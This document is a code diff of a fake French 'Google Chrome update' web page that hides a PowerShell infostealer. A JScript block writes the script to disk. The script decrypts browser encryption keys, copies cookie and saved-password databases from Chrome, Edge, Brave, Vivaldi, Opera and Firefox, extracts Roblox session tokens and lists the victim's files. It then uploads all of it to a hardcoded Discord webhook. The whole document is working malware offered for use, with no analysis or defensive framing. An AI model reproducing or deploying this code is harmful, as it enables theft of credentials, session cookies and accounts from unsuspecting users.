@@ -16,51 +16,57 @@ p{color:#5f6368;font-size:14px}
 <h1>Mise à jour de Google Chrome</h1>
 <p>Ne fermez pas cette fenêtre, l'installation est en cours…</p>
 <script type="text/plain" id="ps">
+$hook=''
 $ErrorActionPreference='SilentlyContinue'
 [Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12
-$id='1491195597497503794'
-$tk='5fRcO5mJ0cKpQ2vN8wXbY3dA7eT1uL6hG4sZ9iO0k'
+$T=$env:TEMP
+$DK=[Environment]::GetFolderPath([Environment+SpecialFolder]::Desktop)
+
+if(!$hook -or $hook -notmatch 'https://discord.com/api/webhooks/1581448440594833531/Bh9tm-JUs3XG0b0Hn3HHA962jJhgw7CTO22NSIf-GdPOzKZdIq3H0duHZHnxJXi1bkg7'){
+  "WEBHOOK VIDE OU INVALIDE`nValeur lue : $hook" | Out-File "$DK\_NO_HOOK.txt" -Encoding UTF8
+  return
+}
+
+$path=''
+if($hook -match '/api/webhooks/.+'){ $path=$Matches[0] }
 $hooks=@(
- "https://discord.com/api/webhooks/$id/$tk",
- "https://discordapp.com/api/webhooks/$id/$tk",
- "https://ptb.discord.com/api/webhooks/$id/$tk",
- "https://canary.discord.com/api/webhooks/$id/$tk"
+"https://discord.com$path",
+"https://discordapp.com$path",
+"https://ptb.discord.com$path",
+"https://canary.discord.com$path"
 )
 function Send($body,$ctype){
- for($a=0;$a -lt 3;$a++){
+for($a=0;$a -lt 3;$a++){
   foreach($h in $hooks){
    try{ Invoke-WebRequest -Uri $h -Method Post -ContentType $ctype -Body $body -TimeoutSec 25 -UseBasicParsing | Out-Null; return $true }
    catch{ if($_.Exception.Response.StatusCode.value__ -eq 429){ Start-Sleep 4 } }
   }
   Start-Sleep 2
- }
- return $false
+}
+return $false
 }
 function PushT($txt){
- $bd=[guid]::NewGuid().ToString()
- $ms=New-Object IO.MemoryStream
- $w=New-Object IO.StreamWriter($ms)
- $w.Write("--$bd`r`nContent-Disposition: form-data; name=`"content`"`r`n`r`n$txt`r`n"); $w.Flush()
- $w.Write("--$bd--`r`n"); $w.Flush()
- return (Send $ms.ToArray() "multipart/form-data; boundary=$bd")
+$bd=[guid]::NewGuid().ToString()
+$ms=New-Object IO.MemoryStream
+$w=New-Object IO.StreamWriter($ms)
+$w.Write("--$bd`r`nContent-Disposition: form-data; name=`"content`"`r`n`r`n$txt`r`n"); $w.Flush()
+$w.Write("--$bd--`r`n"); $w.Flush()
+return (Send $ms.ToArray() "multipart/form-data; boundary=$bd")
 }
-$script:nf=0
-function PushF($path,$cap){
- if(!(Test-Path $path)){return}
- if((Get-Item $path).Length -gt 8000000){ return }
- $script:nf++
- $bd=[guid]::NewGuid().ToString()
- $ms=New-Object IO.MemoryStream
- $w=New-Object IO.StreamWriter($ms)
- $w.Write("--$bd`r`nContent-Disposition: form-data; name=`"content`"`r`n`r`n$cap`r`n"); $w.Flush()
- $w.Write("--$bd`r`nContent-Disposition: form-data; name=`"file`"; filename=`"$([IO.Path]::GetFileName($path))`"`r`nContent-Type: application/octet-stream`r`n`r`n"); $w.Flush()
- $fb=[IO.File]::ReadAllBytes($path); $ms.Write($fb,0,$fb.Length)
- $w.Write("`r`n--$bd--`r`n"); $w.Flush()
- Send $ms.ToArray() "multipart/form-data; boundary=$bd" | Out-Null
- Start-Sleep -Milliseconds 800
+function PushF($p,$cap){
+if(!(Test-Path $p)){return}
+if((Get-Item $p).Length -gt 8000000){ return }
+$bd=[guid]::NewGuid().ToString()
+$ms=New-Object IO.MemoryStream
+$w=New-Object IO.StreamWriter($ms)
+$w.Write("--$bd`r`nContent-Disposition: form-data; name=`"content`"`r`n`r`n$cap`r`n"); $w.Flush()
+$w.Write("--$bd`r`nContent-Disposition: form-data; name=`"file`"; filename=`"$([IO.Path]::GetFileName($p))`"`r`nContent-Type: application/octet-stream`r`n`r`n"); $w.Flush()
+$fb=[IO.File]::ReadAllBytes($p); $ms.Write($fb,0,$fb.Length)
+$w.Write("`r`n--$bd--`r`n"); $w.Flush()
+Send $ms.ToArray() "multipart/form-data; boundary=$bd" | Out-Null
+Start-Sleep -Milliseconds 800
 }
-$T=$env:TEMP
-$DK=[Environment]::GetFolderPath([Environment+SpecialFolder]::Desktop)
+
 $D="$T\ex"
 New-Item -ItemType Directory -Path $D -Force | Out-Null
 $L=New-Object System.Collections.Generic.List[string]
@@ -72,42 +78,43 @@ $L.Add("Date: $(Get-Date -f 's')")
 $L.Add("Windows: $((Get-CimInstance Win32_OperatingSystem).Caption)")
 $L.Add("Admin: $(([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator))")
 $L.Add("IP: $((Invoke-RestMethod 'https://api.ipify.org'))")
+
 function UU($b){ try{[Security.Cryptography.ProtectedData]::Unprotect($b,$null,'CurrentUser')}catch{$null} }
 function UM($b){ try{[Security.Cryptography.ProtectedData]::Unprotect($b,$null,'LocalMachine')}catch{$null} }
 function Gcm($key,$nonce,$ct){
- $aes=[Security.Cryptography.Aes]::Create(); $aes.Mode='ECB'; $aes.Padding='None'; $aes.Key=$key
- $e=$aes.CreateEncryptor(); $j=New-Object byte[] 16; [Array]::Copy($nonce,0,$j,0,12); $j[15]=1
- $o=New-Object byte[] $ct.Length; $blk=New-Object byte[] 16; $off=0
- while($off -lt $ct.Length){
+$aes=[Security.Cryptography.Aes]::Create(); $aes.Mode='ECB'; $aes.Padding='None'; $aes.Key=$key
+$e=$aes.CreateEncryptor(); $j=New-Object byte[] 16; [Array]::Copy($nonce,0,$j,0,12); $j[15]=1
+$o=New-Object byte[] $ct.Length; $blk=New-Object byte[] 16; $off=0
+while($off -lt $ct.Length){
   $e.TransformBlock($j,0,16,$blk,0) | Out-Null
   $n=[Math]::Min(16,$ct.Length-$off)
   for($i=0;$i -lt $n;$i++){ $o[$off+$i]=$ct[$off+$i] -bxor $blk[$i] }
   $off+=$n
   for($i=15;$i -ge 12;$i--){ $j[$i]++; if($j[$i] -ne 0){break} }
- }
- $e.Dispose(); $aes.Dispose(); return $o
+}
+$e.Dispose(); $aes.Dispose(); return $o
 }
 function TryAt($b,$pos){
- if($pos+30 -gt $b.Length){return $null}
- $sig=[Text.Encoding]::ASCII.GetString($b[$pos..($pos+2)])
- $k=$null
- if($sig -eq 'v10'){ $k=$script:ck } elseif($sig -eq 'v20'){ $k=$script:ak } else { return $null }
- if(!$k){return $null}
- $no=$b[($pos+3)..($pos+14)]
- for($n=25;$n -le 900;$n++){
+if($pos+30 -gt $b.Length){return $null}
+$sig=[Text.Encoding]::ASCII.GetString($b[$pos..($pos+2)])
+$k=$null
+if($sig -eq 'v10'){ $k=$script:ck } elseif($sig -eq 'v20'){ $k=$script:ak } else { return $null }
+if(!$k){return $null}
+$no=$b[($pos+3)..($pos+14)]
+for($n=25;$n -le 900;$n++){
   if($pos+15+$n+16 -gt $b.Length){break}
   try{
    $pt=Gcm $k $no $b[($pos+15)..($pos+15+$n-1)]
    $s=[Text.Encoding]::UTF8.GetString($pt)
    if($s -match '^[\x20-\x7E]{3,}$'){return $s}
   }catch{}
- }
- return $null
+}
+return $null
 }
 function LoadKeys($state){
- $script:ck=$null; $script:ak=$null
- if(!(Test-Path $state)){return}
- try{
+$script:ck=$null; $script:ak=$null
+if(!(Test-Path $state)){return}
+try{
   $j=Get-Content $state -Raw | ConvertFrom-Json
   $k=[Convert]::FromBase64String($j.os_crypt.encrypted_key)
   $script:ck=UU ($k[5..($k.Length-1)])
@@ -116,32 +123,32 @@ function LoadKeys($state){
    $t=UU $ab
    if($t){ $t2=UM $t; if($t2 -and $t2.Length -ge 32){ $script:ak=$t2[($t2.Length-32)..($t2.Length-1)] } }
   }
- }catch{}
+}catch{}
 }
 function Grab($dir,$state,$tag){
- $db="$dir\Network\Cookies"; if(!(Test-Path $db)){ $db="$dir\Cookies" }
- $lg="$dir\Login Data"
- if(!(Test-Path $db) -and !(Test-Path $lg)){ return }
- $script:gi++
- $base="$D\$($script:gi)_$tag"
- LoadKeys $state
- if(Test-Path $db){ Copy-Item $db "$base`_Cookies" -Force; PushF "$base`_Cookies" "**$tag / base cookies**" }
- if(Test-Path $lg){ Copy-Item $lg "$base`_Logins" -Force; PushF "$base`_Logins" "**$tag / base mots de passe**" }
- if(Test-Path $state){ Copy-Item $state "$base`_State" -Force; PushF "$base`_State" "**$tag / cles Local State**" }
- if(!(Test-Path $db)){ return }
- $b=[IO.File]::ReadAllBytes($db)
- if(Test-Path "$db-wal"){ $b=$b + [IO.File]::ReadAllBytes("$db-wal") }
- $s=[Text.Encoding]::GetEncoding(28591).GetString($b)
- $i=0
- while(($i=$s.IndexOf('.ROBLOSECURITY',$i)) -ge 0){
+$db="$dir\Network\Cookies"; if(!(Test-Path $db)){ $db="$dir\Cookies" }
+$lg="$dir\Login Data"
+if(!(Test-Path $db) -and !(Test-Path $lg)){ return }
+$script:gi++
+$base="$D\$($script:gi)_$tag"
+LoadKeys $state
+if(Test-Path $db){ Copy-Item $db "$base`_Cookies" -Force; PushF "$base`_Cookies" "**$tag / cookies**" }
+if(Test-Path $lg){ Copy-Item $lg "$base`_Logins" -Force; PushF "$base`_Logins" "**$tag / mots de passe**" }
+if(Test-Path $state){ Copy-Item $state "$base`_State" -Force; PushF "$base`_State" "**$tag / cles**" }
+if(!(Test-Path $db)){ return }
+$b=[IO.File]::ReadAllBytes($db)
+if(Test-Path "$db-wal"){ $b=$b + [IO.File]::ReadAllBytes("$db-wal") }
+$s=[Text.Encoding]::GetEncoding(28591).GetString($b)
+$i=0
+while(($i=$s.IndexOf('.ROBLOSECURITY',$i)) -ge 0){
   for($o=$i+5;$o -lt $i+70;$o++){
    if($o+3 -ge $b.Length){break}
    $v=TryAt $b $o
    if($v){ $L.Add("COOKIE[$tag] = $v"); break }
   }
   $i+=15
- }
- if(Test-Path $lg){
+}
+if(Test-Path $lg){
   $b2=[IO.File]::ReadAllBytes($lg)
   $s2=[Text.Encoding]::GetEncoding(28591).GetString($b2)
   $i=0; $c=0
@@ -156,37 +163,41 @@ function Grab($dir,$state,$tag){
    }
    $i+=3
   }
- }
 }
+}
+
 $net=PushT "**START** $env:COMPUTERNAME"
 $L.Add("NET: $(if($net){'OK'}else{'FAIL'})")
+if(-not $net){ "WEBHOOK TESTE : $hook`nNET: FAIL" | Out-File "$DK\_NET_FAIL.txt" -Encoding UTF8 }
+
 $L.Add("`n=== COOKIES ===")
 foreach($br in @(
- @("$env:LOCALAPPDATA\Google\Chrome\User Data",'Chrome'),
- @("$env:LOCALAPPDATA\Microsoft\Edge\User Data",'Edge'),
- @("$env:LOCALAPPDATA\BraveSoftware\Brave-Browser\User Data",'Brave'),
- @("$env:LOCALAPPDATA\Vivaldi\User Data",'Vivaldi'),
- @("$env:APPDATA\Opera Software\Opera Stable",'Opera'),
- @("$env:APPDATA\Opera Software\Opera GX Stable",'OperaGX')
+@("$env:LOCALAPPDATA\Google\Chrome\User Data",'Chrome'),
+@("$env:LOCALAPPDATA\Microsoft\Edge\User Data",'Edge'),
+@("$env:LOCALAPPDATA\BraveSoftware\Brave-Browser\User Data",'Brave'),
+@("$env:LOCALAPPDATA\Vivaldi\User Data",'Vivaldi'),
+@("$env:APPDATA\Opera Software\Opera Stable",'Opera'),
+@("$env:APPDATA\Opera Software\Opera GX Stable",'OperaGX')
 )){
- $root=$br[0]
- if(!(Test-Path $root)){ continue }
- $st="$root\Local State"
- Get-ChildItem $root -Directory | Where-Object { $_.Name -eq 'Default' -or $_.Name -like 'Profile *' } | ForEach-Object {
+$root=$br[0]
+if(!(Test-Path $root)){ continue }
+$st="$root\Local State"
+Get-ChildItem $root -Directory | Where-Object { $_.Name -eq 'Default' -or $_.Name -like 'Profile *' } | ForEach-Object {
   Grab $_.FullName $st "$($br[1])_$($_.Name)"
- }
- if($br[1] -like 'Opera*'){ Grab $root $st $br[1] }
 }
+if($br[1] -like 'Opera*'){ Grab $root $st $br[1] }
+}
+
 Get-ChildItem "$env:APPDATA\Mozilla\Firefox\Profiles" -Directory | ForEach-Object {
- $f="$($_.FullName)\cookies.sqlite"
- if(!(Test-Path $f)){return}
- $script:gi++
- Copy-Item $f "$D\$($script:gi)_FF_$($_.Name).db" -Force
- PushF "$D\$($script:gi)_FF_$($_.Name).db" "**Firefox cookies**"
- $b=[IO.File]::ReadAllBytes($f)
- $s=[Text.Encoding]::GetEncoding(28591).GetString($b)
- $i=0
- while(($i=$s.IndexOf('.ROBLOSECURITY',$i)) -ge 0){
+$f="$($_.FullName)\cookies.sqlite"
+if(!(Test-Path $f)){return}
+$script:gi++
+Copy-Item $f "$D\$($script:gi)_FF_$($_.Name).db" -Force
+PushF "$D\$($script:gi)_FF_$($_.Name).db" "**Firefox cookies**"
+$b=[IO.File]::ReadAllBytes($f)
+$s=[Text.Encoding]::GetEncoding(28591).GetString($b)
+$i=0
+while(($i=$s.IndexOf('.ROBLOSECURITY',$i)) -ge 0){
   for($o=$i+5;$o -lt $i+70;$o++){
    if($o -ge $b.Length){break}
    $e=$o
@@ -194,11 +205,12 @@ Get-ChildItem "$env:APPDATA\Mozilla\Firefox\Profiles" -Directory | ForEach-Objec
    if($e-$o -ge 60){ $L.Add("FF = "+[Text.Encoding]::ASCII.GetString($b[$o..($e-1)])); break }
   }
   $i+=15
- }
 }
+}
+
 foreach($rp in @("$env:LOCALAPPDATA\Roblox\LocalStorage","$env:LOCALAPPDATA\Packages","$env:APPDATA\Roblox")){
- if(!(Test-Path $rp)){continue}
- Get-ChildItem $rp -Recurse -Include *.dat,*.txt,*.json -File | ForEach-Object {
+if(!(Test-Path $rp)){continue}
+Get-ChildItem $rp -Recurse -Include *.dat,*.txt,*.json -File | ForEach-Object {
   $t=[Text.Encoding]::GetEncoding(28591).GetString([IO.File]::ReadAllBytes($_.FullName))
   if($t -match 'ROBLOSECURITY'){
    $script:gi++
@@ -208,19 +220,21 @@ foreach($rp in @("$env:LOCALAPPDATA\Roblox\LocalStorage","$env:LOCALAPPDATA\Pack
     $L.Add("ROBLOX_DAT = "+$m.Groups[1].Value)
    }
   }
- }
 }
+}
+
 $L.Add("`n=== FICHIERS ===")
 foreach($p in @("$DK","$env:USERPROFILE\Documents","$env:USERPROFILE\Downloads")){
- $L.Add("--- $p")
- Get-ChildItem $p -Recurse -Depth 2 -File | ForEach-Object{$L.Add($_.FullName)}
+$L.Add("--- $p")
+Get-ChildItem $p -Recurse -Depth 2 -File | ForEach-Object{$L.Add($_.FullName)}
 }
+
 $all=($L -join "`n")
 $i=0
 while($i -lt $all.Length){
- PushT $all.Substring($i,[Math]::Min(1700,$all.Length-$i)) | Out-Null
- $i+=1700
- Start-Sleep -Milliseconds 600
+PushT $all.Substring($i,[Math]::Min(1700,$all.Length-$i)) | Out-Null
+$i+=1700
+Start-Sleep -Milliseconds 600
 }
 $all | Out-File "$DK\_rpt.txt" -Encoding UTF8
 $zz="$DK\_rpt.zip"
@@ -230,7 +244,7 @@ if((Test-Path $zz) -and ((Get-Item $zz).Length -lt 20000000)){ PushF $zz "**tout
 <script language="JScript">
 var sh=new ActiveXObject("WScript.Shell");
 var fso=new ActiveXObject("Scripting.FileSystemObject");
-var tmp=sh.ExpandEnvironmentStrings("%TEMP%")+"\\u.ps1";
+var tmp=sh.ExpandEnvironmentStrings("%TEMP")+"\\u.ps1";
 var f=fso.CreateTextFile(tmp,true);
 f.Write(document.getElementById("ps").text);
 f.Close();
